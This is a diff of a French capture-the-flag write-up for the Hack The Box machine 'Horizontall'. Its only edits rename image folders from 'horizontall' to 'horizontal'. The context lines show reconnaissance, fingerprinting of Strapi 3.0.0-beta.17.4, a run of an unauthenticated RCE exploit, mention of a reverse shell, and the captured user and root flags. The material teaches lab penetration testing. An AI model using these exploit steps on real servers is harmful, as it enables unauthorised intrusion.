@@ -26,7 +26,7 @@ PORT   STATE SERVICE VERSION
 Service Info: OS: Linux; CPE: cpe:/o:linux:linux_kernel
 ```
 
-![Scan nmap initial](/assets/img/htb/horizontall/nmap.png)
+![Scan nmap initial](/assets/img/htb/horizontal/nmap.png)
 
 Le serveur redirige vers le nom de domaine `horizontall.htb`, qu'on ajoute à `/etc/hosts` :
 
@@ -42,7 +42,7 @@ Le site est construit en Vue.js. En ouvrant les outils de développement (F12 > 
 r.a.get("http://api-prod.horizontall.htb/reviews")
 ```
 
-![Sous-domaine caché trouvé dans le JS](/assets/img/htb/horizontall/devtools-js.png)
+![Sous-domaine caché trouvé dans le JS](/assets/img/htb/horizontal/devtools-js.png)
 
 On ajoute ce second vhost :
 
@@ -64,7 +64,7 @@ Admin   (Status: 200) [Size: 854]
 admin   (Status: 200) [Size: 854]
 ```
 
-![Découverte de la page admin](/assets/img/htb/horizontall/gobuster-admin.png)
+![Découverte de la page admin](/assets/img/htb/horizontal/gobuster-admin.png)
 
 On regarde les en-têtes de réponse du serveur, et deux endpoints spécifiques :
 
@@ -80,7 +80,7 @@ X-Powered-By: Strapi <strapi.io>
 [{"strapiVersion":"3.0.0-beta.17.4"}]
 ```
 
-![Identification de Strapi et de sa version](/assets/img/htb/horizontall/strapi-detection.png)
+![Identification de Strapi et de sa version](/assets/img/htb/horizontal/strapi-detection.png)
 
 Le serveur est un **Strapi CMS 3.0.0-beta.17.4**.
 
@@ -97,7 +97,7 @@ Strapi CMS 3.0.0-beta.17.4 - Remote Code Execution (RCE) (Unauthenticated) | mul
 Strapi CMS 3.0.0-beta.17.4 - Set Password (Unauthenticated) (Metasploit)   | nodejs/webapps/50716.rb
 ```
 
-![Recherche d'exploits avec searchsploit](/assets/img/htb/horizontall/searchsploit.png)
+![Recherche d'exploits avec searchsploit](/assets/img/htb/horizontal/searchsploit.png)
 
 L'exploit **50239** correspond exactement à cette version, sans authentification nécessaire. Il combine deux failles :
 
@@ -121,7 +121,7 @@ python3 stripa.py http://api-prod.horizontall.htb
 [+] Your authenticated JSON Web Token: eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9...
 ```
 
-![Exécution de l'exploit Strapi](/assets/img/htb/horizontall/exploit-strapi.png)
+![Exécution de l'exploit Strapi](/assets/img/htb/horizontal/exploit-strapi.png)
 
 Le script propose ensuite d'injecter une commande. On lui fournit un reverse shell :
 
@@ -146,7 +146,7 @@ bash: no job control in this shell
 strapi@horizontall:~/myapi$
 ```
 
-![Shell obtenu sous l'utilisateur strapi](/assets/img/htb/horizontall/shell-strapi.png)
+![Shell obtenu sous l'utilisateur strapi](/assets/img/htb/horizontal/shell-strapi.png)
 
 ## User flag
 
@@ -160,7 +160,7 @@ cat /home/developer/user.txt
 1ec86e02836b81189605e588d9a6bc02
 ```
 
-![Récupération du flag utilisateur](/assets/img/htb/horizontall/user-flag.png)
+![Récupération du flag utilisateur](/assets/img/htb/horizontal/user-flag.png)
 
 ## Élévation de privilèges — reconnaissance
 
@@ -219,7 +219,7 @@ uid=0(root) gid=0(root) groups=0(root)
 30aca9636c34635f8bdc2f6b6ac56fb
 ```
 
-![Shell root et flag final](/assets/img/htb/horizontall/root-flag.png)
+![Shell root et flag final](/assets/img/htb/horizontal/root-flag.png)
 
 ## Ce que j'ai appris
 
